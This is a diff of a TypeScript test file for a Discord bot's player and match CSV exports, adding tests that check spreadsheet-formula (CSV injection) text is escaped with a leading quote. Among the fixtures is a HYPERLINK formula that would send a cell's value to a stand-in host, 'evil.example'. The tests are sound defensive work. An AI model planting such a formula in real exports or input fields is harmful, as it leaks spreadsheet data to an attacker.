@@ -299,8 +299,8 @@ describe('export commands', () => {
       ).toEqual(['p1', 'p2', 'p3', 'p4']);
     });
 
-    // Bug: a failed cache write is handled like a failed fetch, so the name Discord returned is thrown away.
-    it.failing('keeps the name fetched from Discord when storing it fails', async () => {
+    // A failed cache write is not a failed fetch: the name Discord returned is used.
+    it('keeps the name fetched from Discord when storing it fails', async () => {
       updatePlayer.mockRejectedValue(new Error('write failed'));
 
       const { csv } = await runExport('export_players');
@@ -469,6 +469,83 @@ describe('export commands', () => {
       const ordinals = records(csv!).map((row) => Number(row.ordinal));
       expect([...ordinals].sort((a, b) => b - a)).toEqual(ordinals);
       expect(records(csv!)[0].discordId).toBe('p2');
+    });
+  });
+
+  // CSV injection: a text cell that starts with = + - @ (or tab / carriage return) is evaluated by spreadsheets.
+  describe('texts that look like spreadsheet formulas', () => {
+    const FORMULAS = {
+      p1: '=HYPERLINK("http://evil.example/?"&A1,"click")',
+      p2: '@SUM(1+1)',
+      p3: '+1+1',
+      p4: '-2+3',
+    };
+
+    beforeEach(() => {
+      storedPlayers = [{ discordId: 'p1', username: 'alice_user', displayName: FORMULAS.p1 }];
+    });
+
+    test('get a single quote in front in the player export, with the usual quoting on top', async () => {
+      const { csv } = await runExport('export_players', createGuild(FORMULAS));
+      const byId = new Map(records(csv!).map((row) => [row.discordId, row.displayName]));
+
+      expect(Object.fromEntries(byId)).toEqual({
+        p1: `'${FORMULAS.p1}`,
+        p2: "'@SUM(1+1)",
+        p3: "'+1+1",
+        p4: "'-2+3",
+      });
+      expect(csv).toContain(`p1,"'=HYPERLINK(""http://evil.example/?""&A1,""click"")",`);
+    });
+
+    test.each(['\tcmd', '\rcmd'])('also when the text starts with %j', async (name) => {
+      const { csv } = await runExport('export_players', createGuild({ p2: name, p3: 'x', p4: 'y' }));
+
+      expect(records(csv!).find((row) => row.discordId === 'p2')!.displayName).toBe(`'${name}`);
+    });
+
+    test('get it in every text column of the match export, and for every name of a team', async () => {
+      storedMatches = [
+        { ...matchResult('=m', '2026-01-02T10:00:00.000Z', ['p1', 'p2'], ['p3', '-id'], 1, '+map'), queueId: '@queue' },
+      ];
+
+      const { csv } = await runExport('export_matches', createGuild(FORMULAS));
+
+      expect(records(csv!)).toEqual([
+        {
+          matchId: "'=m",
+          gamemodeId: 'ctf',
+          queueId: "'@queue",
+          map: "'+map",
+          winningTeam: '1',
+          completedAt: '2026-01-02T10:00:00.000Z',
+          team1Count: '2',
+          team2Count: '2',
+          team1Ids: 'p1;p2',
+          team2Ids: "p3;'-id",
+          team1Names: `'${FORMULAS.p1};'@SUM(1+1)`,
+          team2Names: "'+1+1;'-id",
+        },
+      ]);
+    });
+
+    test('leaves the numbers alone: a negative rating stays a number', async () => {
+      const { csv } = await runExport('export_players', createGuild(FORMULAS));
+
+      // p3 lost both of their matches.
+      const worst = records(csv!).find((row) => row.discordId === 'p3')!;
+      expect(worst.ordinal).toMatch(/^-\d+\.\d{4}$/);
+      expect(Number(worst.ordinal)).toBeLessThan(0);
+    });
+
+    test('leaves ordinary names alone, also with a formula character further in', async () => {
+      const { csv } = await runExport('export_players', createGuild({ p2: 'a=b', p3: 'x-y', p4: 'me@home' }));
+
+      expect(
+        records(csv!)
+          .map((row) => row.displayName)
+          .sort(),
+      ).toEqual([`'${FORMULAS.p1}`, 'a=b', 'me@home', 'x-y'].sort());
     });
   });
 });
